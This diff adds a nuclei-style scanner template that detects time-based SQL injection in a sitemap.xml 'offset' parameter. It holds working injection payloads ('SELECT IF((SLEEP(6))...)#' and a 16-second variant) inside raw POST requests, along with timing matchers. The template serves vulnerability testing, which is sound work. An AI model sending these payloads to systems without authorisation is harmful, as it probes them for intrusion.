@@ -1,0 +1,46 @@
+id: sitemap-sql-injection
+name: Sitemap - SQL Injection
+author: Aravind,j4vaovo
+severity: high
+description: Sitemap is vulnerable to SQL Injection.
+tags:
+- time-based-sqli
+- misconfig
+- sitemap
+- sqli
+- vuln
+- nuclei
+references:
+- https://twitter.com/GodfatherOrwa/status/1647406811216072705?t=fbn0Eu34euKdrn4fL8UqfQ&s=19
+info:
+  cwe-id: CWE-89
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /sitemap.xml?offset=1;SELECT%20IF((SLEEP(6)),1,2356)# HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  - 'POST /sitemap.xml?offset=1;SELECT%20IF((SLEEP(16)),1,2356)# HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - duration_1>=6
+    - status_code_1 == 200
+    - contains(body_1, "sitemap>")
+  - type: dsl
+    condition: and
+    dsl:
+    - duration_2>=16
+    - status_code_2 == 200
+    - contains(body_2, "sitemap>")
